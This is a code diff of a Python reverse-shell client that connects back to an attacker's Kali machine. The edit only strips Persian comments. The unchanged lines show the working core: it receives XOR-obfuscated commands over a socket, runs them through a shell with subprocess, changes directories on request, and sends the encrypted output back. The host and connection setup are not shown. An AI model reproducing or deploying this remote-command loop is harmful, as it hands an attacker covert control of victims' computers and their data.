@@ -3,7 +3,7 @@ import socket
 import subprocess
 import os
 
-XOR_KEY = 0x41  # کلید باید مثل سرور باشد
+XOR_KEY = 0x41  
 
 def xor_encrypt(data):
     return bytes([b ^ XOR_KEY for b in data])
@@ -12,15 +12,13 @@ def xor_decrypt(data):
     return bytes([b ^ XOR_KEY for b in data])
 
 def run_command(cmd):
-    """اجرای دستور و برگرداندن خروجی"""
+
     try:
-        # دستور cd
         if cmd.startswith("cd "):
             path = cmd[3:].strip()
             os.chdir(path)
             return f"Directory changed to: {os.getcwd()}"
         
-        # اجرای سایر دستورات
         result = subprocess.run(
             cmd,
             shell=True,
@@ -52,7 +50,6 @@ def connect_to_kali():
             print("[+] Connected to Kali!")
             
             while True:
-                # دریافت دستور
                 data = b""
                 while True:
                     chunk = client.recv(1)
@@ -64,7 +61,6 @@ def connect_to_kali():
                     print("[-] Connection lost")
                     break
                 
-                # رمزگشایی دستور
                 command = xor_decrypt(data).decode()
                 print(f"[+] Received command: {command}")
                 
@@ -72,10 +68,8 @@ def connect_to_kali():
                     print("[*] Exit command received")
                     break
                 
-                # اجرای دستور
                 output = run_command(command)
                 
-                # رمزنگاری و ارسال پاسخ
                 encrypted_output = xor_encrypt(output.encode())
                 client.sendall(encrypted_output + b'\n')
         
